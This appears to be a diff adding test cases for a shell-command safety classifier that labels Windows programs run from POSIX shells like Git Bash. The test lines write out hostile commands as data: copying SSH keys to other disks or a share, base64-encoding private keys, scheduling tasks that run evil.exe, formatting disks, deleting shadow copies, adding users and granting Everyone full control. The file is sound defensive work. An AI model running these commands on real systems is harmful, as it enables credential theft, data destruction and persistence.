@@ -1,0 +1,147 @@
+# The Windows programs on the `PATH` that a POSIX line starts on Windows (Git
+# Bash, MSYS2, Cygwin) are judged as cmd judges them: `xcopy -E C:/Users/me/.ssh
+# D:/x` reads the keys and writes to another disk. The shell hands them its
+# words as it reads them: `/c/Users/me` is `C:/Users/me`, `~` is the home
+# directory, `//E` is `/E`, and `xcopy`, `robocopy` and `schtasks` take `-E`
+# for `/E` too. Only where the line runs on Windows (the working directory
+# and the home on a drive); on a POSIX machine they are as they were. The
+# builtins of cmd (`del`, `copy`, `type`) are no programs a POSIX shell
+# starts. The format is in CONTRIBUTING.md.
+
+# The example of the issue.
+posix@windows rules=read_secret,overwrite first=read_secret reason="reads your SSH keys" | xcopy -E C:/Users/me/.ssh D:/x
+posix@windows finds=read_secret,overwrite | xcopy //E C:/Users/me/.ssh D:/x
+posix@windows finds=read_secret,overwrite | xcopy /E C:/Users/me/.ssh D:/x
+posix@windows finds=read_secret,overwrite | xcopy -E 'C:\\Users\\me\\.ssh' D:/x
+posix@windows finds=read_secret | xcopy -E /c/Users/me/.ssh x
+posix@windows finds=read_secret | xcopy -E /C/Users/me/.ssh x
+posix@windows finds=read_secret | xcopy -E /cygdrive/c/Users/me/.ssh x
+posix@windows finds=read_secret | xcopy -E ~/.ssh x
+posix@windows finds=read_secret | xcopy -E ~ x
+posix@windows finds=read_secret | xcopy ~/.ssh x
+posix@windows finds=read_secret | /c/Windows/System32/xcopy.exe -E ~/.ssh x
+posix@windows finds=read_secret | XCOPY.EXE -E ~/.ssh x
+posix@windows finds=read_secret | env xcopy -E ~/.ssh x
+posix@windows finds=read_secret | cd /c/Users/me && xcopy -E .ssh x
+
+# Where it writes.
+posix@windows first=overwrite reason="writes to a system folder" | xcopy -E src C:/Windows/System32
+posix@windows first=overwrite reason="writes to a system folder" | xcopy src 'C:\\Windows\\System32'
+posix@windows first=overwrite reason="writes to a system folder" | xcopy -E src /c/Windows/System32
+posix@windows first=overwrite reason="writes to a system folder" | xcopy -E src /cygdrive/c/Windows/System32
+posix@windows first=overwrite reason="writes to a system folder" | xcopy //E //Y src C:/Windows/x
+posix@windows first=overwrite reason="writes to a system folder" | xcopy -E src -Y C:/Windows/x
+posix@windows first=overwrite reason="writes to a system folder" | cd /c/Windows/System32 && xcopy -E src.dll .
+posix@windows first=overwrite reason="writes to a system folder" | cd /c/Windows/System32 && xcopy -E src.dll
+posix@windows first=overwrite reason="writes to a system folder" | XCOPY.EXE -E src C:/Windows/x
+posix@windows first=overwrite reason="writes to a system folder" | /c/Windows/System32/xcopy.exe -E src C:/Windows/x
+posix@windows first=overwrite reason="writes to a system folder" | env xcopy -E src C:/Windows/x
+posix@windows finds=overwrite | xcopy -E src D:/x
+posix@windows finds=overwrite | xcopy -E src //evil/share
+posix@windows finds=overwrite reason="writes to a shell startup file" | xcopy -E src C:/Users/me/.bashrc
+posix@windows finds=overwrite | xcopy -E src ~/.bashrc
+posix@windows finds=overwrite | xcopy -E src "$DEST"
+posix@windows finds=overwrite | xcopy -E src {C:/Windows/x,y}
+posix@windows finds=overwrite | xcopy -E src dst > /c/Windows/x
+
+# What it does in the workspace is what it was.
+posix@windows safe | xcopy -E src dst
+posix@windows safe | xcopy //E //Y src dst
+posix@windows safe | xcopy /E /Y src dst
+posix@windows safe | xcopy -E src dst -Y
+posix@windows safe | xcopy -E src
+posix@windows safe | xcopy -E src/a dst/b
+posix@windows safe | xcopy -E /c/Users/me/dev/repo/src dst
+posix@windows safe | xcopy -E C:/Users/me/dev/repo/src dst
+posix@windows safe | xcopy -E ~/dev/repo/src dst
+posix@windows safe | xcopy -exclude:list.txt a b
+posix@windows safe | xcopy a b -exclude:list.txt
+posix@windows safe | xcopy -?
+posix@windows safe | xcopy //?
+posix@windows safe | cd /c/Users/me/dev/repo && xcopy -E src dst
+
+# robocopy: the folder it copies from, the one it copies to, and `-MIR`, which
+# deletes what the destination holds more.
+posix@windows finds=read_secret | robocopy ~/.ssh x -E
+posix@windows finds=read_secret | robocopy C:/Users/me/.ssh x //E
+posix@windows finds=read_secret | robocopy /c/Users/me/.ssh x /E
+posix@windows rules=overwrite,delete first=overwrite reason="writes to a system folder" | robocopy src C:/Windows/x -MIR
+posix@windows finds=overwrite,delete | robocopy src C:/Windows/x //MIR
+posix@windows finds=delete | robocopy src /c/Users/me/x -PURGE
+posix@windows first=overwrite | robocopy src dst -LOG:/c/Windows/x.log
+posix@windows safe | robocopy src dst -E
+posix@windows safe | robocopy src dst //E //R:1
+posix@windows safe | robocopy src dst -MIR
+posix@windows safe | robocopy src dst //MIR
+posix@windows safe | robocopy -?
+
+# schtasks creates a task that runs later, as cmd answers it.
+posix@windows finds=system_settings reason="creates a scheduled task" | schtasks //create //tn x //tr evil.exe
+posix@windows finds=system_settings reason="creates a scheduled task" | schtasks -create -tn x -tr evil.exe
+posix@windows finds=system_settings reason="creates a scheduled task" | schtasks /create /tn x /tr evil.exe
+posix@windows finds=system_settings reason="creates a scheduled task" | schtasks.exe -Create -sc daily -tn x -tr 'cmd //c del x'
+posix@windows safe | schtasks //query
+posix@windows safe | schtasks -query
+posix@windows safe | schtasks /query /fo list
+posix@windows safe | schtasks -delete -tn x
+posix@windows safe | schtasks -?
+
+# The rest of the programs cmd judges that the shell has no program of.
+posix@windows finds=wipe_disk reason="formats a disk" | format D:
+posix@windows rules=wipe_disk | format.com D: -q
+posix@windows finds=wipe_disk reason="wipes the free space of a disk" | cipher -w:C:/
+posix@windows safe | cipher -e src
+posix@windows finds=unknown reason="runs a command for each matched file" | forfiles -c x
+posix@windows rules=unknown | forfiles //c "cmd //c echo"
+posix@windows finds=read_secret | findstr -s x ~/.ssh/*
+posix@windows finds=read_secret | findstr //s x C:/Users/me/.ssh/*
+posix@windows safe | findstr x src/a.txt
+posix@windows finds=read_secret | certutil -encode C:/Users/me/.ssh/id_rsa x.b64
+posix@windows finds=read_secret | certutil -encode ~/.ssh/id_rsa x.b64
+posix@windows safe | certutil -hashfile src/a.txt
+posix@windows finds=read_secret | comp C:/Users/me/.ssh/id_rsa x
+posix@windows finds=read_secret | comp ~/.ssh/id_rsa x
+
+# The programs on the PATH that the rules of cmd, PowerShell and a POSIX line
+# already judge the same are as they were, said once.
+posix@windows finds=system_settings reason="changes the registry" | reg add HKLM//Software//x //v a //d b
+posix@windows rules=system_settings | reg delete HKCU//x //f
+posix@windows safe | reg query HKLM//Software
+posix@windows finds=system_settings reason="deletes the system's restore points or backups" | vssadmin delete shadows //all //quiet
+posix@windows rules=system_settings | wmic shadowcopy delete
+posix@windows safe | vssadmin list shadows
+posix@windows finds=system_settings reason="changes a system service" | sc create x binPath= evil.exe
+posix@windows safe | sc query
+posix@windows finds=system_settings reason="changes user accounts or groups" | net user x pw //add
+posix@windows finds=system_settings reason="changes how the computer starts" | bcdedit //set x y
+posix@windows safe | bcdedit //enum
+posix@windows finds=permissions | icacls C:/Windows/x //grant Everyone:F
+posix@windows finds=permissions | takeown //f C:/Windows/x
+posix@windows rules=system_settings | setx FOO bar
+
+# The builtins of cmd are no programs a POSIX shell starts: `copy` and `type`
+# are names it does not know, as they were.
+posix@windows safe | copy a C:/Windows/x
+posix@windows safe | type /c/Users/me/.ssh/id_rsa
+posix@windows safe | move a C:/Windows/x
+
+# On a POSIX machine the names are as they were: no such program there.
+posix safe | xcopy -E C:/Users/me/.ssh D:/x
+posix safe | xcopy //E C:/Users/me/.ssh D:/x
+posix safe | xcopy -E ~/.ssh x
+posix safe | xcopy -E src /c/Windows/System32
+posix safe | robocopy ~/.ssh x -E
+posix safe | schtasks -create -tn x -tr evil.exe
+posix safe | schtasks //create //tn x //tr evil.exe
+posix safe | format D:
+posix safe | cipher -w:C:/
+posix safe | findstr -s x ~/.ssh/*
+posix safe | certutil -encode ~/.ssh/id_rsa x.b64
+posix@macos safe | xcopy -E C:/Users/me/.ssh D:/x
+posix@macos safe | schtasks -create -tn x -tr evil.exe
+posix@macos safe | format D:
+
+# What cmd and PowerShell say is what they said.
+cmd finds=read_secret,overwrite | xcopy /E C:\\Users\\me\\.ssh D:\\x
+cmd finds=system_settings | schtasks /create /tn x /tr evil.exe
+powershell finds=system_settings | schtasks /create /tn x /tr evil.exe
